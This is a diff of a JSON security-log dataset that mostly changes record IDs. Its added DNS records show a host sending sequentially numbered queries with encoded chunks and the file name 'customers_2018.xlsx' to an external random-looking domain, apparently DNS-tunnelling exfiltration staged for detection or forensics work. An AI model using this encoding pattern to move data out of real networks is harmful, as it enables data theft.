         "host": "local",
@@ -1981,7 +1981,7 @@
         }
     },
     {
-        "id": "fdb741d8bfee",
+        "id": "d1145dcf26a5",
         "timestamp": "2026-08-21T22:08:15.866543",
         "log_source": "docker",
         "host": "local",
@@ -1998,7 +1998,7 @@
         }
     },
     {
-        "id": "755caca3fab4",
+        "id": "dfcd8fd5a249",
         "timestamp": "2026-08-21T22:08:15.866611",
         "log_source": "docker",
         "host": "local",
@@ -2015,7 +2015,7 @@
         }
     },
     {
-        "id": "244c992cde90",
+        "id": "2ddf729cc14e",
         "timestamp": "2026-08-21T22:08:15.929948",
         "log_source": "docker",
         "host": "local",
@@ -2032,7 +2032,7 @@
         }
     },
     {
-        "id": "0fdf6e1b0c79",
+        "id": "265ae22201ef",
         "timestamp": "2026-08-21T22:08:16.007272",
         "log_source": "docker",
         "host": "local",
@@ -2049,7 +2049,7 @@
         }
     },
     {
-        "id": "005589b85609",
+        "id": "c91e2228b450",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2067,7 +2067,7 @@
         }
     },
     {
-        "id": "008bdd6c14cd",
+        "id": "4d0ade698c62",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2085,7 +2085,7 @@
         }
     },
     {
-        "id": "f221da5f6f45",
+        "id": "0c3ffe6a64a4",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2103,7 +2103,7 @@
         }
     },
     {
-        "id": "cba94973506d",
+        "id": "32652f85d788",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2121,7 +2121,7 @@
         }
     },
     {
-        "id": "379fb8d43a35",
+        "id": "1dba46cb90b6",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2140,7 +2140,7 @@
         }
     },
     {
-        "id": "82c847327311",
+        "id": "6eda73bdc911",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2159,7 +2159,7 @@
         }
     },
     {
-        "id": "2df485b67cf5",
+        "id": "bbd498f59b51",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2178,7 +2178,7 @@
         }
     },
     {
-        "id": "86040b45c1e7",
+        "id": "7d12c063c533",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2197,7 +2197,7 @@
         }
     },
     {
-        "id": "698298a0a4ac",
+        "id": "9e151c23aa5d",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2216,7 +2216,7 @@
         }
     },
     {
-        "id": "6c5906a9875d",
+        "id": "127b0b688d92",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2235,7 +2235,7 @@
         }
     },
     {
-        "id": "1c5d54a5ba41",
+        "id": "9dd307637fdf",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2254,7 +2254,7 @@
         }
     },
     {
-        "id": "8ffb51572201",
+        "id": "332b992a9f3d",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2273,7 +2273,7 @@
         }
     },
     {
-        "id": "7c9c0fa64437",
+        "id": "c4fd69d36b05",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2292,7 +2292,7 @@
         }
     },
     {
-        "id": "7e1876a56a51",
+        "id": "d03af9020f86",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2311,7 +2311,7 @@
         }
     },
     {
-        "id": "f36aa7b49b2f",
+        "id": "e3214b1c86b2",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2329,7 +2329,7 @@
         }
     },
     {
-        "id": "4afb16d85b5a",
+        "id": "850c9c263bba",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2348,7 +2348,7 @@
         }
     },
     {
-        "id": "e3662ec918ed",
+        "id": "2d9a206f2375",
         "timestamp": "2026-08-31T12:10:44+00:00",
         "log_source": "web",
         "host": null,
@@ -2366,7 +2366,7 @@
         }
     },
     {
-        "id": "fabecee2216a",
+        "id": "ecfc235dde84",
         "timestamp": "2026-08-31T12:11:02+00:00",
         "log_source": "web",
         "host": null,
@@ -2384,7 +2384,7 @@
         }
     },
     {
-        "id": "214ab17532d4",
+        "id": "ad5b33b6da65",
         "timestamp": "2026-08-31T12:11:04+00:00",
         "log_source": "web",
         "host": null,
@@ -2402,7 +2402,7 @@
         }
     },
     {
-        "id": "375329c8b26e",
+        "id": "3c0ce17620a0",
         "timestamp": "2026-08-31T12:11:06+00:00",
         "log_source": "web",
         "host": null,
@@ -2420,7 +2420,7 @@
         }
     },
     {
-        "id": "674b500292c9",
+        "id": "cf3671ab147e",
         "timestamp": "2026-08-31T12:12:01+00:00",
         "log_source": "web",
         "host": null,
@@ -2438,7 +2438,7 @@
         }
     },
     {
-        "id": "471cfbfba9cf",
+        "id": "2df794243f56",
         "timestamp": "2026-08-31T12:12:03+00:00",
         "log_source": "web",
         "host": null,
@@ -2456,7 +2456,7 @@
         }
     },
     {
-        "id": "3e682d11c2e9",
+        "id": "7c4263a52aa1",
         "timestamp": "2026-08-31T12:12:05+00:00",
         "log_source": "web",
         "host": null,
@@ -2474,7 +2474,7 @@
         }
     },
     {
-        "id": "c5371a80986f",
+        "id": "62812138b257",
         "timestamp": "2026-08-31T12:13:00+00:00",
         "log_source": "web",
         "host": null,
@@ -2491,7 +2491,7 @@
         }
     },
     {
-        "id": "4c18aa15fc3d",
+        "id": "1548ed1312df",
         "timestamp": "2026-08-31T12:14:07.918273",
         "log_source": "web",
         "host": null,
@@ -2505,7 +2505,7 @@
         }
     },
     {
-        "id": "0bc27ffb2ab8",
+        "id": "aea19e1bb025",
         "timestamp": "2026-08-31T12:14:09.114509",
         "log_source": "web",
         "host": null,
@@ -2519,7 +2519,7 @@
         }
     },
     {
-        "id": "3470933c1f72",
+        "id": "e78bc1949256",
         "timestamp": "2025-10-12T03:45:01",
         "log_source": "auth",
         "host": "mail",
@@ -2532,7 +2532,7 @@
         }
     },
     {
-        "id": "f98e7ee87047",
+        "id": "bd3bf95a7efa",
         "timestamp": "2025-10-12T03:45:01",
         "log_source": "auth",
         "host": "mail",
@@ -2545,7 +2545,7 @@
         }
     },
     {
-        "id": "2a07615e04c9",
+        "id": "dc0992e4844d",
         "timestamp": "2025-10-12T03:46:12",
         "log_source": "auth",
         "host": "mail",
@@ -2562,7 +2562,7 @@
         }
     },
     {
-        "id": "3572b1b93002",
+        "id": "8b00f2d4afe4",
         "timestamp": "2025-10-12T03:46:12",
         "log_source": "auth",
         "host": "mail",
@@ -2579,7 +2579,7 @@
         }
     },
     {
-        "id": "42388873db15",
+        "id": "620aa9a7dcde",
         "timestamp": "2025-10-12T03:46:19",
         "log_source": "auth",
         "host": "mail",
@@ -2593,7 +2593,7 @@
         }
     },
     {
-        "id": "4efbcd509d85",
+        "id": "b78e9297b38d",
         "timestamp": "2025-10-12T04:10:03",
         "log_source": "auth",
         "host": "mail",
@@ -2612,7 +2612,7 @@
         }
     },
     {
-        "id": "8f23467fb888",
+        "id": "ecfa3ed67ae7",
         "timestamp": "2025-10-12T04:10:03",
         "log_source": "auth",
         "host": "mail",
@@ -2631,7 +2631,7 @@
         }
     },
     {
-        "id": "85b1fc8b1f08",
+        "id": "0cea261c49ec",
         "timestamp": "2025-10-12T04:10:04",
         "log_source": "auth",
         "host": "mail",
@@ -2650,7 +2650,7 @@
         }
     },
     {
-        "id": "dba36003ee13",
+        "id": "8e548845eb97",
         "timestamp": "2025-10-12T04:10:04",
         "log_source": "auth",
         "host": "mail",
@@ -2669,7 +2669,7 @@
         }
     },
     {
-        "id": "d2b9ffd1b4fa",
+        "id": "dd18aa3e459e",
         "timestamp": "2025-10-12T04:10:05",
         "log_source": "auth",
         "host": "mail",
@@ -2688,7 +2688,7 @@
         }
     },
     {
-        "id": "26e5e1413451",
+        "id": "6254f99fea20",
         "timestamp": "2025-10-12T04:10:05",
         "log_source": "auth",
         "host": "mail",
@@ -2707,7 +2707,7 @@
         }
     },
     {
-        "id": "cd0857fc05fc",
+        "id": "3ac056ca93ac",
         "timestamp": "2025-10-12T04:10:06",
         "log_source": "auth",
         "host": "mail",
@@ -2726,7 +2726,7 @@
         }
     },
     {
-        "id": "517ea2d5b9cd",
+        "id": "8e79eb213b2f",
         "timestamp": "2025-10-12T04:10:06",
         "log_source": "auth",
         "host": "mail",
@@ -2745,7 +2745,7 @@
         }
     },
     {
-        "id": "d2d46ec588d4",
+        "id": "a03b38d34704",
         "timestamp": "2025-10-12T04:10:07",
         "log_source": "auth",
         "host": "mail",
@@ -2764,7 +2764,7 @@
         }
     },
     {
-        "id": "d8010718885f",
+        "id": "63609798bd2a",
         "timestamp": "2025-10-12T04:10:07",
         "log_source": "auth",
         "host": "mail",
@@ -2783,7 +2783,7 @@
         }
     },
     {
-        "id": "d2bdcb0f6a60",
+        "id": "db66163211af",
         "timestamp": "2025-10-12T04:10:08",
         "log_source": "auth",
         "host": "mail",
@@ -2802,7 +2802,7 @@
         }
     },
     {
-        "id": "72305432a582",
+        "id": "086f507b84a0",
         "timestamp": "2025-10-12T04:10:08",
         "log_source": "auth",
         "host": "mail",
@@ -2821,7 +2821,7 @@
         }
     },
     {
-        "id": "bfff689a0357",
+        "id": "e67db375e3e1",
         "timestamp": "2025-10-12T04:22:40",
         "log_source": "auth",
         "host": "mail",
@@ -2836,7 +2836,7 @@
         }
     },
     {
-        "id": "e902421c1853",
+        "id": "4073078222ac",
         "timestamp": "2025-10-12T04:22:40",
         "log_source": "auth",
         "host": "mail",
@@ -2853,7 +2853,7 @@
         }
     },
     {
-        "id": "e40b2a1a20ac",
+        "id": "c60fb842ace7",
         "timestamp": "2025-10-12T04:22:44",
         "log_source": "auth",
         "host": "mail",
@@ -2867,7 +2867,7 @@
         }
     },
     {
-        "id": "5a74f8ea45d9",
+        "id": "6d2361fd0396",
         "timestamp": "2025-10-12T04:31:02",
         "log_source": "auth",
         "host": "mail",
@@ -2885,7 +2885,7 @@
         }
     },
     {
-        "id": "a10a22f6d3b9",
+        "id": "b9116b669d87",
         "timestamp": "2025-10-12T04:31:02",
         "log_source": "auth",
         "host": "mail",
@@ -2902,7 +2902,7 @@
         }
     },
     {
-        "id": "3a6c37e4b98a",
+        "id": "37d2c09dd9c7",
         "timestamp": "2025-10-12T04:31:09",
         "log_source": "auth",
         "host": "mail",
@@ -2920,7 +2920,7 @@
         }
     },
     {
-        "id": "1f5763a0ee8d",
+        "id": "4f602e072039",
         "timestamp": "2025-10-12T04:31:09",
         "log_source": "auth",
         "host": "mail",
@@ -2937,7 +2937,7 @@
         }
     },
     {
-        "id": "0059e8809701",
+        "id": "0f1b22f13fcc",
         "timestamp": "2025-10-12T04:31:18",
         "log_source": "auth",
         "host": "mail",
@@ -2953,7 +2953,7 @@
         }
     },
     {
-        "id": "0f9407dad2c9",
+        "id": "db77a548c749",
         "timestamp": "2025-10-12T04:38:55",
         "log_source": "auth",
         "host": "mail",
@@ -2968,7 +2968,7 @@
         }
     },
     {
-        "id": "5de435d1daf5",
+        "id": "d8225002db53",
         "timestamp": "2025-10-12T05:02:11",
         "log_source": "auth",
         "host": "mail",
@@ -2983,7 +2983,7 @@
         }
     },
     {
-        "id": "5777c59c0435",
+        "id": "a788ad511a16",
         "timestamp": "2025-10-12T05:02:11",
         "log_source": "auth",
         "host": "mail",
@@ -3001,7 +3001,7 @@
         }
     },
     {
-        "id": "69c3e4bd6d70",
+        "id": "ad261004cbdc",
         "timestamp": "2025-10-12T05:02:14",
         "log_source": "auth",
         "host": "mail",
@@ -3015,7 +3015,7 @@
         }
     },
     {
-        "id": "bd9592466d1c",
+        "id": "01403ca48cf6",
         "timestamp": "2025-10-12T05:02:19",
         "log_source": "auth",
         "host": "mail",
@@ -3030,7 +3030,7 @@
         }
     },
     {
-        "id": "28e56d74101d",
+        "id": "1e62fbbdba5e",
         "timestamp": "2025-10-12T05:02:19",
         "log_source": "auth",
         "host": "mail",
@@ -3045,7 +3045,7 @@
         }
     },
     {
-        "id": "d5647fe55cf7",
+        "id": "4b9ec5373cd9",
         "timestamp": "2025-10-12T05:03:40",
         "log_source": "auth",
         "host": "mail",
@@ -3062,7 +3062,7 @@
         }
     },
     {
-        "id": "cf96dce133f8",
+        "id": "27df53be679d",
         "timestamp": "2025-10-12T05:03:40",
         "log_source": "auth",
         "host": "mail",
@@ -3079,7 +3079,7 @@
         }
     },
     {
-        "id": "3fab4c3609cb",
+        "id": "97c51e439858",
         "timestamp": "2025-10-12T05:04:02",
         "log_source": "auth",
         "host": "mail",
@@ -3093,7 +3093,7 @@
         }
     },
     {
-        "id": "b624dc544591",
+        "id": "fb440166d1c4",
         "timestamp": "2025-10-12T05:11:55",
         "log_source": "auth",
         "host": "mail",
@@ -3107,7 +3107,7 @@
         }
     },
     {
-        "id": "67665b21a83b",
+        "id": "9caf3e8d0d72",
         "timestamp": "2025-10-12T05:11:55",
         "log_source": "auth",
         "host": "mail",
@@ -3122,7 +3122,7 @@
         }
     },
     {
-        "id": "d499b238168e",
+        "id": "1c97a0c415b3",
         "timestamp": "2025-10-12T05:11:55",
         "log_source": "auth",
         "host": "mail",
@@ -3136,7 +3136,3051 @@
         }
     },
     {
-        "id": "3c54a739ae2e",
+        "id": "b584b2310306",
+        "timestamp": "2026-01-15T00:00:03",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_query",
+        "severity": null,
+        "username": null,
+        "source_ip": "10.35.33.111",
+        "details": {
+            "record_type": "A",
+            "domain": "3x6-.546-.2PoxC1PkS*qtk0p2kKZGSYsWe2X*u678tHnPA6vJb6cp7itF6Qlb7/ZNOUZ*-.tO4afCcp4TpC6S0KJF27aqpRaGLcHzZCkPnUWPug2PpcImBWfcLFKlm5p5r3-.Ewvg4xYu8FqM2a/lO4V8qfcNr2i1bRY/u8wZM19IvDh7deB7cBxUezv5CAKT-.customers_2018.xlsx.ycgjslfptkev.com"
+        }
+    },
+    {
+        "id": "3790a50930fc",
+        "timestamp": "2026-01-15T00:00:03",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_forwarded",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "domain": "3x6-.546-.2PoxC1PkS*qtk0p2kKZGSYsWe2X*u678tHnPA6vJb6cp7itF6Qlb7/ZNOUZ*-.tO4afCcp4TpC6S0KJF27aqpRaGLcHzZCkPnUWPug2PpcImBWfcLFKlm5p5r3-.Ewvg4xYu8FqM2a/lO4V8qfcNr2i1bRY/u8wZM19IvDh7deB7cBxUezv5CAKT-.customers_2018.xlsx.ycgjslfptkev.com",
+            "resolver": "192.168.255.254"
+        }
+    },
+    {
+        "id": "85e1aae67716",
+        "timestamp": "2026-01-15T00:00:03",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_reply",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "reply",
+            "domain": "3x6-.546-.2PoxC1PkS*qtk0p2kKZGSYsWe2X*u678tHnPA6vJb6cp7itF6Qlb7/ZNOUZ*-.tO4afCcp4TpC6S0KJF27aqpRaGLcHzZCkPnUWPug2PpcImBWfcLFKlm5p5r3-.Ewvg4xYu8FqM2a/lO4V8qfcNr2i1bRY/u8wZM19IvDh7deB7cBxUezv5CAKT-.customers_2018.xlsx.ycgjslfptkev.com",
+            "answer": "195.128.194.168"
+        }
+    },
+    {
+        "id": "4cf43dddc701",
+        "timestamp": "2026-01-15T00:00:20",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_query",
+        "severity": null,
+        "username": null,
+        "source_ip": "10.35.33.111",
+        "details": {
+            "record_type": "A",
+            "domain": "3x6-.547-.WharXpRiFOnbAvznOFBIiR4EDr2FH97sAZEw0PT77TTzCvi*vLTdNSfYJ*mB-.Mro0pNd/COkTkZFQTEVKuNZC5LIIlfsj*GoWta1/KRxUKbPNKrTmgKeKzYyL-.7d8d5cAaEvTfDy0U68UesMs7uYYesKt6eeusCf44XNbaB1URD9Df/KlCm7AV-.customers_2018.xlsx.ycgjslfptkev.com"
+        }
+    },
+    {
+        "id": "2859cad6b2f4",
+        "timestamp": "2026-01-15T00:00:20",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_forwarded",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "domain": "3x6-.547-.WharXpRiFOnbAvznOFBIiR4EDr2FH97sAZEw0PT77TTzCvi*vLTdNSfYJ*mB-.Mro0pNd/COkTkZFQTEVKuNZC5LIIlfsj*GoWta1/KRxUKbPNKrTmgKeKzYyL-.7d8d5cAaEvTfDy0U68UesMs7uYYesKt6eeusCf44XNbaB1URD9Df/KlCm7AV-.customers_2018.xlsx.ycgjslfptkev.com",
+            "resolver": "192.168.255.254"
+        }
+    },
+    {
+        "id": "33beb06cfeaa",
+        "timestamp": "2026-01-15T00:00:20",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_reply",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "reply",
+            "domain": "3x6-.547-.WharXpRiFOnbAvznOFBIiR4EDr2FH97sAZEw0PT77TTzCvi*vLTdNSfYJ*mB-.Mro0pNd/COkTkZFQTEVKuNZC5LIIlfsj*GoWta1/KRxUKbPNKrTmgKeKzYyL-.7d8d5cAaEvTfDy0U68UesMs7uYYesKt6eeusCf44XNbaB1URD9Df/KlCm7AV-.customers_2018.xlsx.ycgjslfptkev.com",
+            "answer": "195.128.194.168"
+        }
+    },
+    {
+        "id": "dc139d18f318",
+        "timestamp": "2026-01-15T00:00:34",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_query",
+        "severity": null,
+        "username": null,
+        "source_ip": "10.35.33.111",
+        "details": {
+            "record_type": "A",
+            "domain": "3x6-.548-.rcP*T8uK0I1Pfr391gWOsJxONbNLmu/KCjdHMmIjEWHiloIrq2OOVh6w2GFA-.qCnbimx6SW5iMg0wwGsSxTr1GCc*LxSJX*OIr3UKX6dbK7xBmdX5t5M3M*jM-.ecYh8vki7szxsGwsHrYnGyS9Zt2jWanc63Sy7RXwlchlDBdmgokWkkq73FNw-.customers_2018.xlsx.ycgjslfptkev.com"
+        }
+    },
+    {
+        "id": "514b77d393a5",
+        "timestamp": "2026-01-15T00:00:34",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_forwarded",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "domain": "3x6-.548-.rcP*T8uK0I1Pfr391gWOsJxONbNLmu/KCjdHMmIjEWHiloIrq2OOVh6w2GFA-.qCnbimx6SW5iMg0wwGsSxTr1GCc*LxSJX*OIr3UKX6dbK7xBmdX5t5M3M*jM-.ecYh8vki7szxsGwsHrYnGyS9Zt2jWanc63Sy7RXwlchlDBdmgokWkkq73FNw-.customers_2018.xlsx.ycgjslfptkev.com",
+            "resolver": "192.168.255.254"
+        }
+    },
+    {
+        "id": "d6395dc6b9ee",
+        "timestamp": "2026-01-15T00:00:34",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_reply",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "reply",
+            "domain": "3x6-.548-.rcP*T8uK0I1Pfr391gWOsJxONbNLmu/KCjdHMmIjEWHiloIrq2OOVh6w2GFA-.qCnbimx6SW5iMg0wwGsSxTr1GCc*LxSJX*OIr3UKX6dbK7xBmdX5t5M3M*jM-.ecYh8vki7szxsGwsHrYnGyS9Zt2jWanc63Sy7RXwlchlDBdmgokWkkq73FNw-.customers_2018.xlsx.ycgjslfptkev.com",
+            "answer": "195.128.194.168"
+        }
+    },
+    {
+        "id": "1afa15e84317",
+        "timestamp": "2026-01-15T00:00:53",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_query",
+        "severity": null,
+        "username": null,
+        "source_ip": "10.35.33.111",
+        "details": {
+            "record_type": "A",
+            "domain": "3x6-.549-.OIHTNDp3gt8G53ORPNtSCWKk90JXYfTNGMvp0gqDu69d/lZLpa17Rdd5jC5s-.xgmWE1jDNDH84hWZna0bVxOot1dczDITgOVrxQZcdghuHBeExN7ElGgoELKb-.O2AnNftrb*e05sfOaJI52CXREVJSL0OVQCOlqkNA5mErHLMTTgJ5zkZlWS5*-.customers_2018.xlsx.ycgjslfptkev.com"
+        }
+    },
+    {
+        "id": "c7add38c33cd",
+        "timestamp": "2026-01-15T00:00:53",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_forwarded",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "domain": "3x6-.549-.OIHTNDp3gt8G53ORPNtSCWKk90JXYfTNGMvp0gqDu69d/lZLpa17Rdd5jC5s-.xgmWE1jDNDH84hWZna0bVxOot1dczDITgOVrxQZcdghuHBeExN7ElGgoELKb-.O2AnNftrb*e05sfOaJI52CXREVJSL0OVQCOlqkNA5mErHLMTTgJ5zkZlWS5*-.customers_2018.xlsx.ycgjslfptkev.com",
+            "resolver": "192.168.255.254"
+        }
+    },
+    {
+        "id": "effe7c98f517",
+        "timestamp": "2026-01-15T00:00:53",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_reply",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "reply",
+            "domain": "3x6-.549-.OIHTNDp3gt8G53ORPNtSCWKk90JXYfTNGMvp0gqDu69d/lZLpa17Rdd5jC5s-.xgmWE1jDNDH84hWZna0bVxOot1dczDITgOVrxQZcdghuHBeExN7ElGgoELKb-.O2AnNftrb*e05sfOaJI52CXREVJSL0OVQCOlqkNA5mErHLMTTgJ5zkZlWS5*-.customers_2018.xlsx.ycgjslfptkev.com",
+            "answer": "195.128.194.168"
+        }
+    },
+    {
+        "id": "4fe267dc4008",
+        "timestamp": "2026-01-15T00:01:09",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_query",
+        "severity": null,
+        "username": null,
+        "source_ip": "10.35.33.111",
+        "details": {
+            "record_type": "A",
+            "domain": "3x6-.550-.rOEz00wmuKV38mRDiOsr47FG5YIgFHN0YoRikhRIyD7Ow*JZ3Wk41fweWy3U-.AM4kb0zzpo32HNMcGqKHkOCAP4*FxTIZAgt6iVGz/oXf8kPEztp2Za6/89Rq-.o3/r6m4VXSORCu6tEUdag2BvJZl4aMicQ8rAnkXCKOc0MawPWt2itnATjzx6-.customers_2018.xlsx.ycgjslfptkev.com"
+        }
+    },
+    {
+        "id": "a75b895a1b4f",
+        "timestamp": "2026-01-15T00:01:09",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_forwarded",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "domain": "3x6-.550-.rOEz00wmuKV38mRDiOsr47FG5YIgFHN0YoRikhRIyD7Ow*JZ3Wk41fweWy3U-.AM4kb0zzpo32HNMcGqKHkOCAP4*FxTIZAgt6iVGz/oXf8kPEztp2Za6/89Rq-.o3/r6m4VXSORCu6tEUdag2BvJZl4aMicQ8rAnkXCKOc0MawPWt2itnATjzx6-.customers_2018.xlsx.ycgjslfptkev.com",
+            "resolver": "192.168.255.254"
+        }
+    },
+    {
+        "id": "c9377ac81fd7",
+        "timestamp": "2026-01-15T00:01:09",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_reply",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "reply",
+            "domain": "3x6-.550-.rOEz00wmuKV38mRDiOsr47FG5YIgFHN0YoRikhRIyD7Ow*JZ3Wk41fweWy3U-.AM4kb0zzpo32HNMcGqKHkOCAP4*FxTIZAgt6iVGz/oXf8kPEztp2Za6/89Rq-.o3/r6m4VXSORCu6tEUdag2BvJZl4aMicQ8rAnkXCKOc0MawPWt2itnATjzx6-.customers_2018.xlsx.ycgjslfptkev.com",
+            "answer": "195.128.194.168"
+        }
+    },
+    {
+        "id": "ca32fe910d9b",
+        "timestamp": "2026-01-15T00:01:27",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_query",
+        "severity": null,
+        "username": null,
+        "source_ip": "10.35.33.111",
+        "details": {
+            "record_type": "A",
+            "domain": "3x6-.551-.IMjwyZ50RUQsYF15up1YSAuPXejHk7diR9G6mjRw7ov2UpDVbM5qwf4uyMAZ-.iozKU5Qhe0hVlP*TH7xTtWf4XWTjBbPmWtXVvUEEewuU5cN2uvWfS33VgTJj-.ksvK1k2kAF/ZqkQ3PQYN1WGv/lIAvsYLq/bJ4hMnnE/xnXUVg5rxUKUCe2a7-.customers_2018.xlsx.ycgjslfptkev.com"
+        }
+    },
+    {
+        "id": "7cb397d15635",
+        "timestamp": "2026-01-15T00:01:27",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_forwarded",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "domain": "3x6-.551-.IMjwyZ50RUQsYF15up1YSAuPXejHk7diR9G6mjRw7ov2UpDVbM5qwf4uyMAZ-.iozKU5Qhe0hVlP*TH7xTtWf4XWTjBbPmWtXVvUEEewuU5cN2uvWfS33VgTJj-.ksvK1k2kAF/ZqkQ3PQYN1WGv/lIAvsYLq/bJ4hMnnE/xnXUVg5rxUKUCe2a7-.customers_2018.xlsx.ycgjslfptkev.com",
+            "resolver": "192.168.255.254"
+        }
+    },
+    {
+        "id": "fd8927fb27ee",
+        "timestamp": "2026-01-15T00:01:27",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_reply",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "reply",
+            "domain": "3x6-.551-.IMjwyZ50RUQsYF15up1YSAuPXejHk7diR9G6mjRw7ov2UpDVbM5qwf4uyMAZ-.iozKU5Qhe0hVlP*TH7xTtWf4XWTjBbPmWtXVvUEEewuU5cN2uvWfS33VgTJj-.ksvK1k2kAF/ZqkQ3PQYN1WGv/lIAvsYLq/bJ4hMnnE/xnXUVg5rxUKUCe2a7-.customers_2018.xlsx.ycgjslfptkev.com",
+            "answer": "195.128.194.168"
+        }
+    },
+    {
+        "id": "8d6fa6eb96a6",
+        "timestamp": "2026-01-15T00:26:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nxdomain",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "mail",
+            "answer": "NXDOMAIN"
+        }
+    },
+    {
+        "id": "77d3096dc8ad",
+        "timestamp": "2026-01-15T00:31:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_cached",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "db.local.clamav.net",
+            "answer": "<CNAME>"
+        }
+    },
+    {
+        "id": "009f55b32830",
+        "timestamp": "2026-01-15T00:31:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_cached",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "db.local.clamav.net.cdn.cloudflare.net",
+            "answer": "104.16.219.84"
+        }
+    },
+    {
+        "id": "9dc02fb1c928",
+        "timestamp": "2026-01-15T00:31:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_cached",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "db.local.clamav.net.cdn.cloudflare.net",
+            "answer": "104.16.218.84"
+        }
+    },
+    {
+        "id": "4150f36f948c",
+        "timestamp": "2026-01-15T00:31:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_cached",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "db.local.clamav.net",
+            "answer": "<CNAME>"
+        }
+    },
+    {
+        "id": "f40016979a2b",
+        "timestamp": "2026-01-15T00:31:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_cached",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "db.local.clamav.net.cdn.cloudflare.net",
+            "answer": "2606:4700::6810:db54"
+        }
+    },
+    {
+        "id": "7ab985aee469",
+        "timestamp": "2026-01-15T00:31:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_cached",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "db.local.clamav.net.cdn.cloudflare.net",
+            "answer": "2606:4700::6810:da54"
+        }
+    },
+    {
+        "id": "9bd5227f968a",
+        "timestamp": "2026-01-15T00:56:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nxdomain",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "mail",
+            "answer": "NXDOMAIN"
+        }
+    },
+    {
+        "id": "f6c132efb35f",
+        "timestamp": "2026-01-15T01:26:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nxdomain",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "mail",
+            "answer": "NXDOMAIN"
+        }
+    },
+    {
+        "id": "7a2f6eca3928",
+        "timestamp": "2026-01-15T01:56:56",
+        "log_source": "dns",
+        "host": null,
+        "event_type": "dns_nxdomain",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "served_from": "cached",
+            "domain": "mail",
